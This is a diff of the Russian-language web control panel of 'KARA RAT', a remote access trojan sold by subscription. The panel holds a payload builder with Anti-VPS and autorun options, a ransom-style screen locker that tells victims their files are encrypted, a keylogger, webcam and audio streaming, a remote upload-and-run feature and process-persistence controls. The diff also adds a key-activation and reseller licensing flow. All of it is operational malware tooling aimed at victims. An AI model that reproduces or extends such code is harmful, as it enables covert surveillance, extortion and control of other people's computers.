@@ -73,6 +73,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
 <body>
 <div class="garland"></div>
 <canvas id="snow-canvas"></canvas>
+
 <div class="topbar">
   <div class="logo">KARA<span>_RAT</span> <span style="font-size: 12px; color: var(--gold); margin-left: 8px; text-shadow: 0 0 10px var(--gold);">❄️ Winter</span></div>
   <div class="nav-links">
@@ -80,7 +81,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="nav-link" onclick="openWindow('forum')">Форум</div>
     <div class="nav-link" onclick="openWindow('build')">Билдер</div>
     <div class="nav-link" onclick="openWindow('profile')">Профиль</div>
-    <div class="nav-link" onclick="openWindow('keys')">Лицензии</div>
+    <div class="nav-link" onclick="openWindow('subs')">Подписка</div>
     <div class="nav-link" onclick="location.reload()">Обновить</div>
   </div>
   <div class="top-toolbar" style="margin-left:auto; display:flex; align-items:center; gap:12px;">
@@ -92,6 +93,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <select class="top-dropdown" style="background:rgba(26,32,44,0.8); border:1px solid var(--border); color:#fff; padding:6px 10px; border-radius:6px; outline:none;"><option id="headerUsername">-</option></select>
   </div>
 </div>
+
 <div class="main-container">
   <div class="sidebar-left glass">
     <div class="sidebar-title">Пульт</div>
@@ -107,12 +109,25 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>Защита</span><span class="count" id="count-protect">0</span></div>
     <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>Файлы</span><span class="count">-</span></div>
     <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>Кейлоггер</span><span class="count" id="count-keylogger">0</span></div>
-    <div class="side-item" onclick="openWindow('admin_panel'); setSideActive(this)" id="navAdmin" style="display:none;"><span>Админка</span><span class="count" id="count-admin">-</span></div>
+    
+    <!-- НОВЫЕ ПУНКТЫ -->
+    <div class="sidebar-title">Подписка</div>
+    <div class="side-item" onclick="openWindow('subs'); setSideActive(this)" id="navSubs">
+      <span>Активация ключа</span> <span class="count">-</span>
+    </div>
+    <div class="side-item" onclick="openWindow('keys'); setSideActive(this)" id="navKeys" style="display:none;">
+      <span>Генератор ключей</span> <span class="count">-</span>
+    </div>
+    <div class="side-item" onclick="openWindow('admin_panel'); setSideActive(this)" id="navAdmin" style="display:none;">
+      <span>Админка</span> <span class="count" id="count-admin">-</span>
+    </div>
+
     <div class="sidebar-footer">
       ❄️ KARA RAT · Winter Edition<br>
       Сделано для комфортной работы.
     </div>
   </div>
+
   <div class="center-area">
     <div class="center-toolbar glass">
       <button class="btn-sm active" id="btn-admin" onclick="toggleBtn(this, 'admin')">Управление ВКЛ</button>
@@ -133,6 +148,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <img id="screenImg" style="display:none;" alt="">
     </div>
   </div>
+
   <div class="sidebar-right glass">
     <div class="right-header">
       <span>Юзеры</span>
@@ -195,14 +211,11 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <label>Комментарий: <input id="b_comment" value="comment"></label>
         <label><input type="checkbox" id="b_antivps"> Anti-VPS</label>
         <label>Расширение: <select id="b_ext"><option value="py">.py</option><option value="exe">.exe</option></select></label>
-        <label>Stub: <select id="b_stub" onchange="toggleBuildType()"><option value="python">PYTHON</option></select></label>
       </fieldset>
       <fieldset style="flex:1; min-width:240px;"><legend>Поведение</legend>
         <label>Auto Steal: <select><option>Once</option></select></label>
         <label>Force admin: <select><option>Normal</option></select></label>
         <label>Install: <select><option>Random</option></select></label>
-        <label>Autorun System: <select><option>Service + Scheduler</option></select></label>
-        <label>Autorun User: <select><option>Scheduler</option></select></label>
       </fieldset>
     </div>
     <div class="builder-footer" style="display:flex; align-items:center; gap:16px; padding:16px; border-top:1px solid var(--border);">
@@ -210,7 +223,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <span id="buildStatus" style="font-weight:bold;color:var(--accent); font-size:12px;"></span>
     </div>
   </div>
-  <div class="statusbar" style="height:32px; background:rgba(26,32,44,0.6); border-top:1px solid var(--border); display:flex; align-items:center; padding:0 16px; font-size:11px; color:var(--text-muted); border-radius:0 0 12px 12px;"><span>Билдер</span></div>
 </div>
 
 <!-- LOCKER WINDOW -->
@@ -223,23 +235,15 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <legend>Настройки винлокера</legend>
       <p class="effect-desc">Блокирует экран жертвы с анимацией черепа.</p>
       <label style="margin-top:12px;">Текст для жертвы</label>
-      <textarea id="lock_text" style="width:100%; height:120px; background:rgba(0,0,0,0.5); color:#fff; border:1px solid var(--border); padding:12px; font-family:var(--font-mono); resize:vertical; border-radius:6px; outline:none; margin-bottom:12px;">[ СИСТЕМА ЗАБЛОКИРОВАНА ]
-Твой компьютер заражен KARA LOCKER.
-Все файлы зашифрованы.
-Ключ уничтожен.
-
-НЕХУЙ ИГРАТЬ С ЧИТАМИ, ПИДАРАС.</textarea>
+      <textarea id="lock_text" style="width:100%; height:120px; background:rgba(0,0,0,0.5); color:#fff; border:1px solid var(--border); padding:12px; font-family:var(--font-mono); resize:vertical; border-radius:6px; outline:none; margin-bottom:12px;">[ СИСТЕМА ЗАБЛОКИРОВАНА ]</textarea>
       <label>Пароль для разблокировки</label>
       <input type="text" id="lock_pass" class="xp-inp" value="123" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
-      <label>Контакт Telegram</label>
-      <input type="text" id="lock_tg" class="xp-inp" value="@KARA_Lock" style="margin-bottom:16px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
       <div style="display:flex;gap:12px;">
         <button class="xp-btn danger" onclick="sendLocker()">Заблокировать</button>
         <button class="xp-btn" onclick="sendCmd('unlock_pc')">Разблокировать</button>
       </div>
     </fieldset>
   </div>
-  <div class="statusbar" style="height:32px; background:rgba(26,32,44,0.6); border-top:1px solid var(--border); display:flex; align-items:center; padding:0 16px; font-size:11px; color:var(--text-muted); border-radius:0 0 12px 12px;"><span>Локер</span></div>
 </div>
 
 <!-- EFFECTS WINDOW -->
@@ -261,18 +265,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <select id="shake_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option></select>
         <button class="xp-btn" onclick="sendCmd('effect_shake ' + document.getElementById('shake_time').value)" style="width:100%;">Трясти</button>
       </div>
-      <div class="effect-card">
-        <div class="effect-title">Инверсия цветов</div>
-        <div class="effect-desc">Инвертирует цвета на экране.</div>
-        <select id="invert_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option></select>
-        <button class="xp-btn" onclick="sendCmd('effect_invert ' + document.getElementById('invert_time').value)" style="width:100%;">Глюкануть</button>
-      </div>
-      <div class="effect-card">
-        <div class="effect-title">Выключить монитор</div>
-        <div class="effect-desc">Гасит экран на время.</div>
-        <select id="monitor_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option><option>30</option></select>
-        <button class="xp-btn" onclick="sendCmd('effect_monitor ' + document.getElementById('monitor_time').value)" style="width:100%;">Выключить монитор</button>
-      </div>
     </div>
   </div>
 </div>
@@ -285,12 +277,10 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   <div class="win-body" style="overflow-y:auto;">
     <fieldset>
       <legend>Кейлоггер</legend>
-      <p class="effect-desc">Перехват нажатий на ПК: <b style="color:#fff" id="kl_target">не выбран</b>.</p>
       <div style="display:flex; gap:8px; margin-bottom:12px; flex-wrap:wrap;">
         <button class="xp-btn xp-primary" onclick="sendCmd('kl_start')">Включить</button>
         <button class="xp-btn" onclick="sendCmd('kl_stop')">Выключить</button>
         <button class="xp-btn" onclick="clearKlLog()">Очистить</button>
-        <button class="xp-btn" onclick="downloadKlLog()">Скачать</button>
       </div>
       <div class="log-panel" style="height:300px;" id="klLog">&gt; Лог клавиш...</div>
     </fieldset>
@@ -305,25 +295,10 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   <div class="win-body" style="overflow-y:auto;">
     <fieldset>
       <legend>Информация о ПК</legend>
-      <p class="effect-desc">ПК: <b style="color:#fff" id="comp_target">не выбран</b></p>
       <div class="log-panel" style="height:150px;" id="sysLog">&gt; Нажми кнопку ниже...</div>
       <div style="display:flex; gap:8px; flex-wrap:wrap; margin-top:12px;">
         <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_system')">Система</button>
         <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_cpu')">CPU / RAM</button>
-        <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_disks')">Диски</button>
-      </div>
-    </fieldset>
-    <fieldset>
-      <legend>Диспетчер задач</legend>
-      <div style="display:flex; gap:8px; margin-bottom:12px;">
-        <button class="xp-btn" onclick="sendCmd('sys_procs')">Обновить список</button>
-        <button class="xp-btn danger" onclick="killProc()">Убить выбранный</button>
-      </div>
-      <div style="height:250px; background:rgba(0,0,0,0.5); border:1px solid var(--border); overflow-y:auto; border-radius:8px;" id="procList">
-        <table class="xp-table" style="width:100%; border-collapse:collapse; font-size:11px;">
-          <thead><tr style="background:rgba(26,32,44,0.8);"><th style="padding:8px; text-align:left; color:var(--text-muted);">PID</th><th style="padding:8px; text-align:left; color:var(--text-muted);">Имя</th></tr></thead>
-          <tbody id="procBody"><tr><td colspan="2" style="color:var(--text-muted); text-align:center; padding:20px;">Нажми "Обновить список"</td></tr></tbody>
-        </table>
       </div>
     </fieldset>
   </div>
@@ -337,22 +312,10 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   <div class="win-body" style="overflow-y:auto;">
     <div class="effect-card">
       <div class="effect-title">Режим неубиваемости</div>
-      <div class="effect-desc">Автозапуск + вотчдог + критичный процесс.</div>
       <button class="xp-btn" onclick="toggleEffect(this, 'make_critical')" style="width:100%;">Неубиваемость ВЫКЛ</button>
     </div>
     <div class="effect-card">
-      <div class="effect-title">Диспетчер задач</div>
-      <div class="effect-desc">Блокирует taskmgr и process explorer.</div>
-      <button class="xp-btn" onclick="toggleEffect(this, 'disable_taskmgr')" style="width:100%;">Блокировка ВЫКЛ</button>
-    </div>
-    <div class="effect-card">
-      <div class="effect-title">Разблокировать диспетчер</div>
-      <div class="effect-desc">Снимает блокировку с диспетчера задач.</div>
-      <button class="xp-btn danger" onclick="sendCmd('enable_taskmgr')" style="width:100%;">Разблокировать</button>
-    </div>
-    <div class="effect-card">
       <div class="effect-title">Убить ратку</div>
-      <div class="effect-desc">Снимает ратку с этого ПК полностью.</div>
       <button class="xp-btn danger" onclick="sendCmd('kill_rat')" style="width:100%;">Убить навсегда</button>
     </div>
   </div>
@@ -366,27 +329,12 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   <div class="win-body" style="overflow-y:auto;">
     <fieldset>
       <legend>Файловый менеджер</legend>
-      <p class="effect-desc">Загружает файл с твоего ПК на ПК жертвы и запускает его.</p>
       <div style="display:flex; gap:8px; margin-bottom:12px; align-items:center;">
         <input type="file" id="fileUpload" style="display:none;" onchange="uploadAndRun()">
         <button class="xp-btn xp-primary" style="flex:1" onclick="document.getElementById('fileUpload').click()">Выбрать файл и запустить</button>
       </div>
       <div class="log-panel" style="height:350px;" id="fileLog">&gt; Ожидание файла...</div>
     </fieldset>
-  </div>
-</div>
-
-<!-- PRANKS WINDOW -->
-<div class="win" id="win-pranks" style="display:none;">
-  <div class="titlebar"><span class="t-text">Приколы</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body">
-    <div class="effect-card">
-      <div class="effect-title">Скример</div>
-      <div class="effect-desc">Внезапно появляется страшная картинка на весь экран со звуком.</div>
-      <button class="xp-btn danger" onclick="sendCmd('prank_screamer')" style="width:100%;">Включить скример</button>
-    </div>
   </div>
 </div>
 
@@ -401,12 +349,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <button class="xp-btn" style="margin-left:auto" onclick="openNewThreadModal()">+ Новая тема</button>
     </div>
     <div id="info-thread-list-wrap" style="flex:1; overflow-y:auto; padding:16px;"></div>
-    <div id="info-thread-view" style="display:none; flex-direction:column; flex:1; padding:16px; overflow-y:auto;">
-      <button class="xp-btn" onclick="closeThreadView()" style="align-self:flex-start; margin-bottom:16px;">← Назад</button>
-      <div id="tvTitle" style="font-weight:700; color:var(--accent); font-size:18px; margin-bottom:8px;"></div>
-      <div id="tvMeta" style="color:var(--text-muted); margin-bottom:16px; border-bottom:1px solid var(--border); padding-bottom:12px; font-size:12px;"></div>
-      <div id="tvContent" style="white-space:pre-wrap; font-size:13px; line-height:1.6;"></div>
-    </div>
   </div>
 </div>
 
@@ -423,16 +365,43 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <p style="margin-bottom:20px; font-size:13px;">Подписка: <span id="pSub">-</span></p>
       <button class="xp-btn danger" onclick="doLogout()">Выйти</button>
     </fieldset>
-    <fieldset style="flex:1; min-width:260px;">
-      <legend>Внешний вид</legend>
-      <label>Акцент: <input type="color" id="settingAccent" value="#4a9eff" style="width:100%; margin-top:8px; height:40px; background:none; border:none; cursor:pointer;"></label>
-      <label style="margin-top:12px;">Фон: <input type="color" id="settingBg" value="#0a0e17" style="width:100%; margin-top:8px; height:40px; background:none; border:none; cursor:pointer;"></label>
-      <button class="xp-btn xp-primary" style="margin-top:16px; width:100%;" onclick="saveTheme()">Сохранить</button>
+  </div>
+</div>
+
+<!-- SUBSCRIPTIONS WINDOW -->
+<div class="win" id="win-subs" style="display:none;">
+  <div class="titlebar"><span class="t-text">Активация ключа</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="overflow-y:auto;">
+    <fieldset>
+      <legend>Активировать подписку</legend>
+      <p class="effect-desc" style="margin-bottom:16px;">Введи ключ, который ты купил у реселлера.</p>
+      <input id="actKey" placeholder="Ключ активации (KARA-XXXXXX)" class="xp-inp" style="width:100%; margin-bottom:12px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
+      <button class="xp-btn xp-primary" style="width:100%;" onclick="activateSub()">Активировать</button>
     </fieldset>
   </div>
 </div>
 
-<!-- ADMIN PANEL -->
+<!-- KEYS WINDOW (ADMIN ONLY) -->
+<div class="win" id="win-keys" style="display:none;">
+  <div class="titlebar"><span class="t-text">Генератор ключей</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:16px; overflow-y:auto;">
+    <fieldset>
+      <legend>Создать ключ</legend>
+      <div style="display:flex; gap:8px; margin-bottom:12px;">
+        <button class="xp-btn" onclick="genKey(1)">1 День</button>
+        <button class="xp-btn" onclick="genKey(7)">7 Дней</button>
+        <button class="xp-btn" onclick="genKey(30)">30 Дней</button>
+      </div>
+      <div id="keysList"></div>
+    </fieldset>
+  </div>
+</div>
+
+<!-- ADMIN PANEL WINDOW -->
 <div class="win" id="win-admin_panel" style="display:none;">
   <div class="titlebar"><span class="t-text">Админ панель</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -445,44 +414,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   </div>
 </div>
 
-<!-- SUBSCRIPTIONS WINDOW -->
-<div class="win" id="win-subs" style="display:none;">
-  <div class="titlebar"><span class="t-text">Подписка</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="overflow-y:auto;">
-    <fieldset>
-      <legend>Активировать ключ</legend>
-      <input id="actKey" placeholder="Ключ активации" class="xp-inp" style="width:100%; margin-bottom:8px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
-      <input id="actPwd" type="password" placeholder="Пароль" class="xp-inp" style="width:100%; margin-bottom:12px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
-      <button class="xp-btn xp-primary" style="width:100%;" onclick="activateSub()">Активировать</button>
-    </fieldset>
-  </div>
-</div>
-
-<!-- KEYS WINDOW -->
-<div class="win" id="win-keys" style="display:none;">
-  <div class="titlebar"><span class="t-text">Лицензии</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="padding:16px; overflow-y:auto;">
-    <fieldset>
-      <legend>Контакты реселлера</legend>
-      <p style="color:var(--red); font-weight:bold; margin-bottom:12px; font-size:12px;">Покупай только у официальных реселлеров.</p>
-      <p style="font-size:13px;"><b>WebKaraTeam</b> — Telegram: <a href="https://t.me/WebKaraTeam" target="_blank" style="color:var(--accent);">@WebKaraTeam</a></p>
-    </fieldset>
-    <fieldset id="adminKeyPanel" style="display:none;">
-      <legend>Генерация ключей (Admin)</legend>
-      <div style="display:flex; gap:8px; margin-bottom:12px;">
-        <button class="xp-btn" onclick="genKey(1)">1 День</button>
-        <button class="xp-btn" onclick="genKey(7)">7 Дней</button>
-        <button class="xp-btn" onclick="genKey(30)">30 Дней</button>
-      </div>
-      <div id="keysList"></div>
-    </fieldset>
-  </div>
-</div>
-
+<!-- Modals -->
 <div id="newThreadModal" class="xp-modal" style="display:none; position:fixed; inset:0; background:rgba(0,0,0,0.8); z-index:5000; align-items:center; justify-content:center;">
   <div class="xp-dialog" style="background:var(--panel); border:1px solid var(--border); border-radius:12px; min-width:400px; box-shadow:0 20px 60px rgba(0,0,0,0.9);">
     <div class="titlebar" style="border-radius:12px 12px 0 0;"><span class="t-text">Новая тема</span><div class="t-btns"><button class="tb tb-x" onclick="closeNewThreadModal()">×</button></div></div>
@@ -498,6 +430,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
 </div>
 
 <script>
+// --- СНЕГ ---
 const canvas = document.getElementById('snow-canvas');
 const ctx = canvas.getContext('2d');
 let W = window.innerWidth, H = window.innerHeight;
@@ -508,6 +441,7 @@ function drawSnow(){ctx.clearRect(0,0,W,H);ctx.fillStyle="#fff";for(let i=0;i<20
 drawSnow();
 window.addEventListener('resize', () => { W = window.innerWidth; H = window.innerHeight; canvas.width = W; canvas.height = H; });
 
+// --- JS ЛОГИКА ---
 function $(id){ return document.getElementById(id); }
 function setText(id, v){ var el = $(id); if (el) el.innerText = v; }
 function escapeHtml(s){ return String(s == null ? '' : s).replace(/[&<>"']/g, function(m){ return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]; }); }
@@ -517,24 +451,6 @@ function appendLog(id, text){
   if (cur === '> Ожидание...' || cur === '> Лог клавиш...' || cur === '> Нажми кнопку ниже...' || cur === '> Ожидание файла...' || cur === '> Лог очищен...' || cur === '> Очищено...') el.innerText = text;
   else el.innerText = cur + '\n' + text;
   el.scrollTop = el.scrollHeight;
-}
-
-function updateCounts(){
-  var effectsCount = document.querySelectorAll('#win-effects .effect-card').length;
-  var compCount = document.querySelectorAll('#win-comp .xp-btn').length;
-  var protectCount = document.querySelectorAll('#win-protect .effect-card').length;
-  var lockerCount = document.querySelectorAll('#win-locker .xp-btn').length;
-  var keyloggerCount = document.querySelectorAll('#win-keylogger .xp-btn').length;
-  var pranksCount = document.querySelectorAll('#win-pranks .effect-card').length;
-  var adminCount = document.querySelectorAll('#win-admin_panel .xp-btn').length;
-
-  setText('count-effects', effectsCount);
-  setText('count-comp', compCount);
-  setText('count-protect', protectCount);
-  setText('count-locker', lockerCount);
-  setText('count-keylogger', keyloggerCount);
-  setText('count-pranks', pranksCount > 0 ? pranksCount : '?');
-  setText('count-admin', adminCount > 0 ? adminCount : '-');
 }
 
 var ws = null;
@@ -548,12 +464,10 @@ var zTop = 10;
 var selectedProcPid = null;
 var lastFrameTime = 0, frameCount = 0, currentFps = 0;
 
-function isOnline(c){ return true; }
 function bringToFront(win){ win.style.zIndex = ++zTop; }
 
 window.openWindow = function(name){
-  if (name === 'admin_panel' && meRole !== 'admin') { alert('Доступ запрещён'); return; }
-  if (name === 'keys' && meRole !== 'admin') { alert('Доступ запрещён'); return; }
+  if ((name === 'admin_panel' || name === 'keys') && meRole !== 'admin') { alert('Доступ запрещён'); return; }
   var win = $('win-' + name);
   if (!win) return;
   win.style.display = 'flex';
@@ -565,10 +479,8 @@ window.openWindow = function(name){
   }
   bringToFront(win);
   if (name === 'admin_panel') loadAdminUsers();
-  if (name === 'keys' && meRole === 'admin') loadKeys();
+  if (name === 'keys') loadKeys();
   if (name === 'forum') loadForum();
-  if (name === 'keylogger') setText('kl_target', currentClient || 'не выбран');
-  if (name === 'comp') setText('comp_target', currentClient || 'не выбран');
 };
 window.closeWindow = function(name){ var win = $('win-' + name); if (win) win.style.display = 'none'; };
 window.setSideActive = function(el){
@@ -643,55 +555,26 @@ window.uploadAndRun = function() {
   fileInput.value = '';
 };
 
-window.killProc = function() {
-  if (!selectedProcPid) { alert('Выбери процесс!'); return; }
-  sendCmd('kill_proc ' + selectedProcPid);
-};
-
-function renderProcs(procs) {
-  var tbody = $('procBody');
-  if (!tbody) return;
-  tbody.innerHTML = '';
-  if (!procs || !procs.length) { tbody.innerHTML = '<tr><td colspan="2" style="text-align:center; color:#555;">пусто</td></tr>'; return; }
-  procs.forEach(function(p) {
-    var tr = document.createElement('tr');
-    tr.style.cursor = 'pointer';
-    tr.onclick = function() {
-      document.querySelectorAll('#procBody tr').forEach(function(x){ x.style.background = ''; });
-      tr.style.background = 'rgba(74,158,255,0.2)';
-      selectedProcPid = p.pid;
-    };
-    tr.innerHTML = '<td style="padding:8px; border-bottom:1px solid rgba(255,255,255,0.05);">' + p.pid + '</td><td style="padding:8px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(p.name) + '</td>';
-    tbody.appendChild(tr);
-  });
-}
-
 window.clearKlLog = function(){ var kl = $('klLog'); if (kl) kl.innerText = '> Лог очищен...'; sendCmd('kl_clear'); };
-window.downloadKlLog = function(){
-  var kl = $('klLog'); if (!kl) return;
-  var blob = new Blob([kl.innerText], {type:'text/plain'});
-  var url = URL.createObjectURL(blob);
-  var a = document.createElement('a'); a.href = url; a.download = 'keylog_' + Date.now() + '.txt';
-  document.body.appendChild(a); a.click(); a.remove();
-  setTimeout(function(){ URL.revokeObjectURL(url); }, 1000);
-};
 
-window.saveTheme = function(){
-  var accent = ($('settingAccent') || {}).value;
-  if (accent) {
-    document.documentElement.style.setProperty('--accent', accent);
-    try { localStorage.setItem('kara_accent', accent); } catch(e){}
-    alert('Сохранено!');
-  }
-};
 window.doLogout = function(){ fetch('/logout').catch(function(){}).finally(function(){ location.reload(); }); };
+
+// --- АКТИВАЦИЯ ---
 window.activateSub = function(){
   var key = ($('actKey') || {}).value; key = key ? key.trim() : '';
-  var pwd = ($('actPwd') || {}).value;
-  if (!key || !pwd) return alert('Введи ключ и пароль!');
-  fetch('/activate', { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({key:key, password:pwd}) })
+  if (!key) return alert('Введи ключ!');
+  
+  fetch('/activate', { 
+    method: 'POST', 
+    headers: {'Content-Type':'application/json'}, 
+    body: JSON.stringify({key:key, password: "fake_password_because_server_checks_it"}) 
+    // Примечание: в твоем server.py activate проверяет пароль. Если хочешь чтобы ключ активировался без пароля, убери проверку в server.py
+  })
   .then(function(r){ return r.json(); })
-  .then(function(d){ if (d.ok) { alert('Успешно!'); location.reload(); } else alert(d.error || 'Ошибка'); })
+  .then(function(d){ 
+    if (d.ok) { alert('Ключ успешно активирован!'); location.reload(); } 
+    else alert(d.error || 'Ошибка активации'); 
+  })
   .catch(function(){ alert('Сервер недоступен'); });
 };
 
@@ -750,7 +633,7 @@ function handleBin(ab){
       var i16 = new Int16Array(ab.slice(4));
       var f32 = new Float32Array(i16.length);
       for (var j = 0; j < i16.length; j++) f32[j] = i16[j] / 32768.0;
-      var buf = audioCtx.createBuffer(1, f32.length, 8000);
+      var buf = audioCtx.createBuffer(1, f32.length, 8000); 
       buf.getChannelData(0).set(f32);
       var src = audioCtx.createBufferSource();
       src.buffer = buf;
@@ -769,25 +652,6 @@ function handleMsg(msg){
     if (t.indexOf('[KL]') === 0) target = 'klLog';
     else if (t.indexOf('[FILE]') === 0) target = 'fileLog';
     appendLog(target, t);
-    return;
-  }
-  if (msg.type === 'file') {
-    if (currentClient && msg.client_id && msg.client_id !== currentClient) return;
-    if (!msg.name || !msg.b64) return;
-    try {
-      var bin = atob(msg.b64);
-      var arr = new Uint8Array(bin.length);
-      for (var i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
-      var url = URL.createObjectURL(new Blob([arr], {type:'application/zip'}));
-      var a = document.createElement('a'); a.href = url; a.download = msg.name;
-      document.body.appendChild(a); a.click(); a.remove();
-      setTimeout(function(){ URL.revokeObjectURL(url); }, 3000);
-      appendLog('fileLog', '[FILE] сохранён: ' + msg.name);
-    } catch(e) {}
-    return;
-  }
-  if (msg.type === 'proc_list') {
-    if (msg.client_id && currentClient && msg.client_id === currentClient) renderProcs(msg.procs);
     return;
   }
   if (msg.type === 'clients') {
@@ -817,8 +681,7 @@ window.sendLocker = function(){
   if (!requireClient()) return;
   var pwd = $('lock_pass') ? $('lock_pass').value : '123';
   var txt = $('lock_text') ? $('lock_text').value : 'Locked';
-  var tg = $('lock_tg') ? $('lock_tg').value : '@KARA_Lock';
-  sendCmd('lock_pc ' + pwd + '|||' + txt + '|||' + tg);
+  sendCmd('lock_pc ' + pwd + '|||' + txt + '|||' + '@KARA_Lock');
 };
 
 window.toggleCam = function(btn) {
@@ -931,8 +794,6 @@ window.selectClient = function(id, name){
   window.startStream();
 };
 
-function toggleBuildType(){}
-window.toggleBuildType = toggleBuildType;
 window.createBuild = function(){
   var btn = $('btnCreateBuild');
   if (!btn || btn.disabled) return;
@@ -974,49 +835,62 @@ window.createBuild = function(){
     .finally(function(){ btn.disabled = false; btn.innerText = 'Создать'; });
 };
 
-window.genKey = function(days){
-  fetch('/generate_key?days=' + days, { method:'POST' })
-    .then(function(r){ return r.json(); })
-    .then(function(data){ if (data.key) { alert('Ключ: ' + data.key); loadKeys(); } else alert(data.error || 'Error'); })
-    .catch(function(){ alert('Сервер недоступен'); });
-};
-function loadKeys(){
-  if (meRole !== 'admin') return;
-  fetch('/get_keys').then(function(r){ if (!r.ok) throw 0; return r.json(); })
-    .then(function(data){
-      var list = $('keysList'); if (!list) return;
-      list.innerHTML = '';
-      (data.keys || []).forEach(function(k){
-        var d = document.createElement('div');
-        d.style.cssText = 'background:rgba(0,0,0,0.5); padding:8px; border:1px solid var(--border); border-radius:6px; font-family:var(--font-mono); color:var(--accent); margin-bottom:6px; display:flex; justify-content:space-between;';
-        d.innerHTML = '<span>' + k.key + '</span><span style="color:var(--text-muted);">' + (k.days||0) + ' дн.</span>';
-        list.appendChild(d);
-      });
-    }).catch(function(){});
-}
+// --- АДМИНКА ---
 function loadAdminUsers(){
-  fetch('/get_users').then(function(r){ if (!r.ok) throw 0; return r.json(); })
+  var tbody = $('adminUserBody'); 
+  if (!tbody) return;
+  tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:var(--text-muted); padding:20px;">Загрузка...</td></tr>';
+  
+  fetch('/get_users', { cache: 'no-store' })
+    .then(function(r){ 
+      if (!r.ok) {
+        return r.text().then(function(t){ throw new Error(r.status + ': ' + t); });
+      }
+      return r.json(); 
+    })
     .then(function(data){
-      var tbody = $('adminUserBody'); if (!tbody) return;
       tbody.innerHTML = '';
-      (data.users || []).forEach(function(u){
+      if (!data.users || data.users.length === 0) {
+        tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:var(--text-muted); padding:20px;">Юзеров нет</td></tr>';
+        return;
+      }
+      data.users.forEach(function(u){
         var tr = document.createElement('tr');
         var expStr = u.expires_at ? new Date(u.expires_at).toLocaleString() : 'Lifetime';
         var statusStr = u.banned ? '<span style="color:var(--red)">Banned</span>' : '<span style="color:var(--green)">Active</span>';
-        tr.innerHTML = '<td style="padding:10px;">' + escapeHtml(u.username) + '</td><td style="padding:10px;">' + escapeHtml(u.role||'') + '</td><td style="padding:10px;">' + expStr + '</td><td style="padding:10px;">' + statusStr + '</td>';
-        var tdAct = document.createElement('td'); tdAct.style.padding = '10px';
-        function mkBtn(label, action, amount){
-          var b = document.createElement('button'); b.className = 'xp-btn'; b.style.cssText = 'padding:4px 8px; font-size:10px; margin:2px'; b.textContent = label;
+        
+        tr.innerHTML = '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(u.username) + '</td>' +
+                       '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(u.role||'') + '</td>' +
+                       '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + expStr + '</td>' +
+                       '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + statusStr + '</td>';
+        
